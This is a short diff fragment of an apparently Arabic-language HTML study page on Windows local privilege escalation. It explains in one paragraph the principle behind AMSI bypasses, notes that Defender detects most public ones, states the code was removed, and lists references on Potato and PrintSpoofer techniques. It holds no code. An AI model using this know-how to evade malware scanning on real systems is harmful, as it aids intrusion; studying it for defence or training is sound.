 <p class="k k-note"><strong>الـ bypasses بتشتغل على فكرة واحدة‏:‏</strong> إنك تخلي الـ process يفتكر إن AMSI مش شغال‏،‏ أو تبوّظ نتيجة الفحص جوه الـ process نفسه — بس معظم الـ bypasses العامة المعروفة <strong>Defender بيكشفها بالـ signature</strong> دلوقتي‏،‏ والفحص نفسه ممكن يتسجل‏.‏</p>
 <blockquote>
 <p class="k k-tip">الكود اتشال من النوتة دي‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s161">المراجع <a class="anchor" href="#Windows-Local-PrivEsc-s161" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s162">المراجع <a class="anchor" href="#Windows-Local-PrivEsc-s162" aria-label="لينك القسم ده">#</a></h2>
 <ul>
 <li><a href="https://jlajara.gitlab.io/Potatoes_Windows_Privesc">Potatoes – Windows Privilege Escalation (Jorge Lajara)</a> — مصدر رسومات الـ Potatoes</li>
 <li><a href="https://itm4n.github.io/printspoofer-abusing-impersonate-privileges/">PrintSpoofer – Abusing Impersonation Privileges (itm4n)</a></li>
